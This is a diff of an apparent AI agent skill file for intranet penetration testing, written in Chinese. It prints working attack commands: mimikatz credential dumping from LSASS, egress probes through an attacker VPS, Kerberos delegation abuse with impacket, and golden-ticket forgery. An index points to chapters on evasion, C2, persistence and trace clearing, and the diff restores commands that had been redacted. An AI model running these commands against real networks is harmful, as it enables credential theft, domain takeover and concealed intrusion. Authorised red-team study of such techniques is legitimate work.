@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/intranet-penetration-testing/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/intranet-penetration-testing/SKILL.md on 2026-10-21 -->
+
 ---
 name: intranet-penetration-testing
 description: 内网渗透测试深度专业技能：本地信息收集与凭证窃取(mimikatz/LSASS/ntds.dit)、内网探测与隐藏隧道(frp/Chisel/DNS/ICMP)、Windows/Linux提权、横向移动矩阵(IPC/WMI/DCOM/PSEXEC)、AD域渗透与域控接管(Zerologon/Kerberoast/ADCS)、权限维持与痕迹清除、免杀与C2、AI大模型内网攻击面(Ollama/vLLM/向量数据库/RAG/MCP/Agent)、AI辅助红队作战(路径分析/免杀增强/自动化)
 version: 1.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/intranet-penetration-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/intranet-penetration-testing/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/intranet-penetration-testing`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/intranet-penetration-testing/…')`，不要相对 `references/legacy/` 解析。
 
@@ -116,7 +121,7 @@ Get-MpComputerStatus 2>$null | Select RealTimeProtectionEnabled
 ```
 # 管理员/SYSTEM权限，先提权
 mimikatz # privilege::debug
-mimikatz # token:<REDACTED>
+mimikatz # token::elevate
 mimikatz # sekurlsa::logonpasswords          # 抓LSASS中登录凭据(明文+NTLM)
 
 # Win10/2012R2+默认不存明文，开启WDigest后重启/重登可抓明文
@@ -312,7 +317,7 @@ Yasso.exe all -H 10.10.10.1/24
 ### 4.1 连通性判断
 ```bash
 # 分别测试各协议出网(内网边界/防火墙策略)
-ping 8.8.8.8                       # ICMP
+ping 198.51.100.8                       # ICMP
 curl -x http://<vps>:8080 http://example.com   # HTTP(S)代理出网
 nslookup <dnslog>.dnslog.cn <vps_ip>           # DNS出网(仅53)
 nc -vz <vps> 53 ; nc -vz <vps> 443             # TCP端口出网
@@ -621,7 +626,7 @@ hashcat -m 18200 asrep.txt wordlist.txt
 # 委派滥用(约束委派→域管)
 python3 findDelegation.py domain/user:pass
 python3 getST.py -spn cifs/DC.domain domain/user:pass -impersonate administrator -dc-ip <DC>
-python3 wmiexec.py -k -no-pass domain/<EMAIL-REDACTED>
+python3 wmiexec.py -k -no-pass domain/administrator@DC.domain
 # 黄金票据(需要krbtgt hash,伪造任意用户)
 mimikatz "kerberos::golden /user:administrator /domain:xxx /sid:xxx /krbtgt:<hash> /ptt"
 # 白银票据(服务票据伪造,免接触KDC)
@@ -995,3 +1000,28 @@ POST http://<ip>:<port>/mcp
 
 - 手法：`docs/playbooks/内网扫描与横向.md`
 - 工具：`python3 tools/tunnel-kit/internal_scan.py --help`
+
+## 壳层新增（2026-11-21 同步）
+
+> 完整原文（含完整 CVE 表 / 变体矩阵 / 命令全集）：`skill_view(name='intranet-penetration-testing', file_path='references/full.md')`
+<!-- split-index -->
+## Section index
+- [概述](references/split-01-section.md)
+- [一、本地信息收集（打点后的第一站）](references/split-02-section.md)
+- [二、凭证窃取（密码是内网通行证）](references/split-03-section.md)
+- [三、内网网络信息收集](references/split-04-section.md)
+- [四、隐藏通信隧道](references/split-05-section.md)
+- [五、Windows权限提升](references/split-06-windows.md)
+- [六、Linux权限提升](references/split-07-linux.md)
+- [七、横向移动矩阵](references/split-08-section.md)
+- [八、AD域渗透](references/split-09-ad.md)
+- [九、权限维持](references/split-10-section.md)
+- [十、痕迹清除](references/split-11-section.md)
+- [十一、免杀与C2](references/split-12-c2.md)
+- [十二、AI大模型内网攻击面（新增·前沿）](references/split-13-ai.md)
+- [十三、AI大模型辅助内网渗透（新增·前沿）](references/split-14-ai.md)
+- [十四、工具链](references/split-15-section.md)
+- [十五、内网渗透测试检查清单（高级版）](references/split-16-section.md)
+- [十六、修复建议（高级）](references/split-17-section.md)
+- [注意事项](references/split-18-section.md)
+- [真源](references/split-19-section.md)
